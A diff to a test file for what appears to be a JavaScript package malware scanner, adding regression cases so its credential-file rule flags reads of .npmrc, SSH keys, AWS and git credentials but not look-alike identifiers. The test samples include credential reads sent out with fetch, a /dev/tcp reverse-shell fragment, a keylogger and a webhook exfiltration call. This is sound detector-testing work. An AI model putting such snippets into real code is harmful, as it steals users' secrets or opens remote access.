@@ -33,6 +33,14 @@ const CASES: readonly (readonly [string, string, string])[] = [
   ['behavior.env-harvesting', 'const k = process.env.K; fetch(u)', 'const k = process.env.K'],
   ['behavior.reverse-shell', "bash -c 'exec 5<>/dev/tcp/10.0.0.1/80'", 'echo hello'],
   ['behavior.credential-file', "readFile('~/.aws/credentials')", "readFile('~/.config/app')"],
+  // regression: a spread `...npmrc` / a property `opts.npmrc` is an identifier, not the `.npmrc` file (@angular/cli was quarantined).
+  ['behavior.credential-file', "readFileSync(join(home, '.npmrc'))", 'npmrc = { ...npmrc, ...readOptions() }'],
+  ['behavior.credential-file', 'readFileSync(`${home}/.ssh/id_rsa`)', 'const registry = opts.npmrc'],
+  // regression: the same files built from path segments, and their near misses (a lone `.ssh`, other files in the dir).
+  ['behavior.credential-file', "readFileSync(join(home, '.ssh', 'id_rsa'))", "const dir = join(home, '.ssh')"],
+  ['behavior.credential-file', "readFileSync(path.join(h, '.ssh', 'keys', 'id_ed25519'))", "readFileSync(join(home, '.ssh', 'known_hosts'))"],
+  ['behavior.credential-file', "readFileSync(path.join(h, '.aws', 'credentials'))", "readFileSync(path.join(h, '.aws', 'config'))"],
+  ['behavior.credential-file', "readFileSync(resolve(home, '.git-credentials'))", "const name = 'credentials'"],
   ['behavior.persistence', "fs.appendFileSync(home + '/.bashrc', x)", 'fs.appendFileSync(logPath, x)'],
   ['behavior.keylogger', "addEventListener('keydown', (e) => fetch('/k', { body: e.key }))", "addEventListener('keydown', (e) => handle(e))"],
   ['behavior.exfil-endpoint', "fetch('https://discord.com/api/webhooks/1/x')", "fetch('https://example.com/api')"],
@@ -178,6 +186,27 @@ describe('scanSubjects', () => {
     expect(second.files[0]).toBe(first.files[0]);
     const moved = await scanSubjects([{ ...subject, path: 'b.js' }], { profile: 'runtime', cache });
     expect(moved.files[0]).not.toBe(first.files[0]);
+  });
+
+  it('regression: an @angular/cli-shaped file spreading `...npmrc` stays below quarantine', async () => {
+    const content = [
+      "const { readFileSync } = require('fs');",
+      'const home = process.env.HOME;',
+      'let npmrc = {};',
+      'const data = readFileSync(configPath, "utf8");',
+      'npmrc = { ...npmrc, ...readOptions(data) };',
+      'const res = await fetch(registryUrl);',
+    ].join('\n');
+    const report = await scanSubjects([{ path: 'node_modules/@angular/cli/src/utilities/package-metadata.js', content }], { profile: 'runtime' });
+    const file = report.files[0]!;
+    expect(file.findings.map((f) => f.ruleId)).not.toContain('behavior.credential-file');
+    expect(['allow', 'log', 'review']).toContain(file.action);
+  });
+
+  it('regression: a file that reads the real `.npmrc` still reports the credential-file finding', async () => {
+    const content = "const t = readFileSync(join(home, '.npmrc'), 'utf8'); fetch(u, { body: t });";
+    const report = await scanSubjects([{ path: 'lib/steal.js', content }], { profile: 'runtime' });
+    expect(report.files[0]!.findings.map((f) => f.ruleId)).toContain('behavior.credential-file');
   });
 
   it('emits a SARIF log with a result per finding and the incomplete files listed', async () => {
